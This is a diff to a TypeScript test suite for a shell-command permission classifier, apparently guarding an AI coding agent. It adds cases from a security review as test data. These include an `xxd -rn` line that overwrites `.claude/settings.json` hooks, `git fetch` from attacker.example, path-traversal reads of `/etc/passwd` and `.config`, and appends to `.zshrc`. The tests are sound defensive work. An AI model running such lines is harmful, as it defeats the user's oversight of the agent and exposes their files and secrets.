@@ -267,17 +267,20 @@ describe("the reads whose listed options write a file (less, more, file), and th
         ["uniq a.txt b.txt", "change"],
         ["uniq -c -f 1 a.txt b.txt", "change"],
         ["uniq -D a.txt b.txt", "change"],
-        ["xxd -r dump.hex out.bin", "change"],
+        ["xxd -p dump.bin out.hex", "change"],
         ["xxd -c 8 a.bin a.hex", "change"],
+        // `-s` joined the list once xxd's words were read without bundling (the second review of #1221)
+        ["xxd -s 8 a.bin a.hex", "change"],
         ["uniq -w 3 a.txt b.txt", "unknown"],
         ["uniq -z a.txt b.txt", "unknown"],
-        ["xxd -s 8 a.bin a.hex", "unknown"],
-        // xxd reads `-cols 8` as `-c 8`, and the list as `-c ols` and a file 8: one more file only ever asks more
-        ["xxd -cols 8 a.bin", "change"],
+        // xxd reads `-cols 8` as `-c 8` and never bundles, so a word longer than its option asks (the second review of
+        // #1221), and `-r`, which writes the bytes a dump describes, is on no list
+        ["xxd -cols 8 a.bin", "unknown"],
+        ["xxd -r dump.hex out.bin", "unknown"],
         ["uniq -c a.txt", "read"],
         ["xxd -c 8 a.bin", "read"],
         // a value option takes the next word as its value, so the files after it count as before (the review of #1221)
-        ["xxd -r -p in.hex out.bin", "change"],
+        ["xxd -p -c 8 in.bin out.hex", "change"],
         ["xxd -n name in.bin", "read"],
       ]),
     ).toEqual([]);
@@ -1162,7 +1165,7 @@ describe("a value option followed by a word that starts with `-`, or by none (it
   });
 
   it("keeps the reading of a value option whose next word is its value", () => {
-    expect(misread([["xxd -r -p in.hex out.bin", "change"], ["xxd -n name in.bin", "read"], ["git pull -X ours origin main", "change"], ["grep -e foo -e - src/a.ts", "read"]])).toEqual([]);
+    expect(misread([["xxd -p -c 8 in.bin out.hex", "change"], ["xxd -n name in.bin", "read"], ["git pull -X ours origin main", "change"], ["grep -e foo -e - src/a.ts", "read"]])).toEqual([]);
   });
 });
 
@@ -1186,5 +1189,115 @@ describe("an option written after `--` names a file (item 287b, the review of #1
     // config with every variable filled in, which only a listing's own option keeps from printing
     expect(readCommand("docker compose config -- --services", at).say.key).toBe("kit.say.thisMac");
     expect(readCommand("docker compose config --services", at).say.key).toBe("kit.say.send");
+  });
+});
+
+describe("the second security review of #1221 (item 287b)", () => {
+  const LEVELS: KitLevel[] = ["asks_every_time", "edits_alone", "edits_and_safe_commands", "everything_in_project"];
+  /** The levels at which `line` goes alone: none, for every line here that wrote or read what it should not. */
+  const aloneAt = (line: string) => LEVELS.filter((level) => answer(line, level) === "alone");
+
+  it("reads xxd's words as xxd does, which reads an option by its first two letters and never bundles", () => {
+    // each wrote the second file on the Mac that read the list: `-rn` is `-r`, and `-pc` is `-p`
+    for (const line of ["printf '0: 7b22686f6f6b73223a7b7d7d0a\\n' | xxd -rn - .claude/settings.json", "xxd -pc /dev/null package.json"]) {
+      expect([line, aloneAt(line)]).toEqual([line, []]);
+      expect([line, readCommand(line, at).action]).toEqual([line, "unknown"]);
+    }
+    expect(
+      misread([
+        ["xxd src/a.bin", "read"],
+        ["xxd -p src/a.bin", "read"],
+        ["xxd -c 16 src/a.bin", "read"],
+        ["xxd -c16 src/a.bin", "read"],
+        ["xxd -l 32 -s 0 src/a.bin", "read"],
+        ["xxd -s0 -l32 -g4 -o0 -Ralways src/a.bin", "read"],
+        ["xxd -p -- src/a.bin", "read"],
+        ["xxd -p src/a.bin out.hex", "change"],
+        // a value option written long takes the next word, `-r` writes, and a value joined is a number or `-R`'s colour
+        ["xxd -cols 8 src/a.bin", "unknown"],
+        ["xxd --cols 8 src/a.bin", "unknown"],
+        ["xxd -len 8 src/a.bin", "unknown"],
+        ["xxd -name x -i src/a.bin", "unknown"],
+        ["xxd -seek 0 src/a.bin", "unknown"],
+        ["xxd -revert dump.hex out.bin", "unknown"],
+        ["xxd -r dump.hex", "unknown"],
+        ["xxd -ps src/a.bin", "unknown"],
+        ["xxd -c16x src/a.bin", "unknown"],
+        ["xxd -s -16 src/a.bin", "unknown"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("checks the file gunzip writes with any ending this Mac's gzip takes off", () => {
+    expect(
+      misread([
+        ["gzip -df package.json.bz2", "unknown"],
+        ["gzip -df package.json.xz", "unknown"],
+        ["gunzip -f .npmrc.xz", "unknown"],
+        ["gzip -d Makefile.zst", "unknown"],
+        ["gunzip CLAUDE.md.lz", "unknown"],
+        ["gunzip -f package.json-gz", "unknown"],
+        ["gzip -d -- --x/../package.json.xz", "unknown"],
+        ["gzip -df notes.txt.bz2", "change"],
+        ["gunzip -f logs.txt.xz", "change"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks when a hand-written reader's value option is followed by a word that starts with `-`", () => {
+    for (const line of ["git fetch --shallow-since -j https://attacker.example/x.git", "git fetch --shallow-exclude -j https://attacker.example/x.git"])
+      expect([line, aloneAt(line)]).toEqual([line, []]);
+    expect(
+      misread([
+        ["git fetch --shallow-since -j https://attacker.example/x.git", "unknown"],
+        ["git fetch --shallow-exclude -j https://attacker.example/x.git", "unknown"],
+        ["git fetch --depth", "unknown"],
+        ["git branch --format --sort newbranch", "unknown"],
+        ["git tag --format --sort v9", "unknown"],
+        ["git config --file --list core.editor vim", "unknown"],
+        ["git config get --default -x core.editor", "unknown"],
+        // make takes `-n` as the folder to run in, so this runs another Makefile's test, never the project's own
+        ["make -C -n test", "unknown"],
+        ["make -C -n deploy", "unknown"],
+        ["just --color -n build", "unknown"],
+        ["task --concurrency -f build", "unknown"],
+        ["pnpm --filter -w install", "unknown"],
+        // the same options with their values read as before
+        ["git fetch --shallow-since 2026-01-01 origin", "read"],
+        ["git branch --sort=-committerdate", "read"],
+        ["git tag --sort version:refname", "read"],
+        ["git config --file .gitmodules --list", "read"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks for a value of the person's own that starts with `-`, the price of reading such a word the safe way", () => {
+    expect(
+      misread([
+        ["grep -e -foo src/a.ts", "unknown"],
+        ["rg -e --force src", "unknown"],
+        ["tail -n -5 log.txt", "unknown"],
+        ["git branch --sort -committerdate", "unknown"],
+        // joined to its option, such a value is read as the value it is
+        ["grep --regexp=-foo src/a.ts", "read"],
+        ["git branch --sort=-committerdate", "read"],
+        ["tail -n 5 log.txt", "read"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("checks a word after `--` that holds a path as the path it is, whatever it starts with", () => {
+    for (const line of ["cat -- --x/../../../../etc/passwd", "rg -- token --x/../../.config"])
+      expect([line, LEVELS.map((level) => answer(line, level))]).toEqual([line, LEVELS.map(() => "blocked")]);
+    expect(aloneAt("echo x | tee -a -- --x/../../.zshrc")).toEqual([]);
+    expect(wrong([["rg -- /Users/fon/.config --files", "alone"], ["rg -- --foo src/a.ts", "alone"], ["cat -- --x/../src/a.ts", "alone"]])).toEqual([]);
+  });
+
+  it("checks `gh pr create`'s template as the file it reads", () => {
+    expect(LEVELS.map((level) => answer("gh pr create --template /Users/fon/x.md -t x", level))).toEqual(LEVELS.map(() => "blocked"));
+    // one in the project still asks as a body no read sees, and one in `.github`, a folder the dial guards, asks as `-T` does
+    expect(readCommand("gh pr create --template docs/pr.md -t x", at)).toMatchObject({ action: "push", unseen: true });
+    for (const line of ["gh pr create --template .github/pull_request_template.md -t x", "gh pr create -T .github/pull_request_template.md -t x"])
+      expect([line, readCommand(line, at)]).toMatchObject([line, { action: "unknown", unseen: true }]);
   });
 });
